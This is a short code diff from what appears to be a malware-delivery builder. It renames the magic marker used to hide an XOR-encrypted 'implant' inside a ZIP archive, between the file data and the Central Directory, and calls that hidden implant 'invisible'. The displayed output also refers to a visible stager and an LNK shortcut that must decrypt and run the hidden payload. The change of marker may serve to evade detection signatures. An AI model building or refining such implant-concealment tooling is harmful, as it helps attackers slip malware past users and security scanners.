@@ -8,7 +8,7 @@ from pathlib import Path
 from .ui     import section, ok, err, info, grey
 from .config import ROOT, IMPLANT_OUT, resolve_dir
 
-_PAYLOAD_MAGIC = b'RIZZOPLD'
+_PAYLOAD_MAGIC = b'THORNPLD'
 
 def _xor(data: bytes, key: bytes) -> bytes:
     return bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
@@ -99,7 +99,7 @@ def embed_in_zip(cfg: dict) -> bool:
     print()
     section("ZIP Structure")
     info(f"  [0 – {cd_off}]  local file data")
-    info(f"  [{cd_off}]       → RIZZOPLD magic + uint32-LE length + XOR-encrypted implant  (invisible)")
+    info(f"  [{cd_off}]       → THORNPLD magic + uint32-LE length + XOR-encrypted implant  (invisible)")
     info(f"  [{cd_off + len(blob)}]  → Central Directory  (offset patched in EOCD)")
     print()
     info(f"  {stager_name: <28} stager  (visible in ZIP)")
@@ -109,7 +109,7 @@ def embed_in_zip(cfg: dict) -> bool:
     print(f"    {grey(cmd)}")
     print()
     info("Regenerate the LNK (option [5]) with the above command, then re-run option [6].")
-    info("Stager must: read ZIP bytes → find RIZZOPLD → uint32-LE length → XOR-decrypt")
+    info("Stager must: read ZIP bytes → find THORNPLD → uint32-LE length → XOR-decrypt")
     print()
     ok(f"Delivery package ready:  {rel}")
     return True
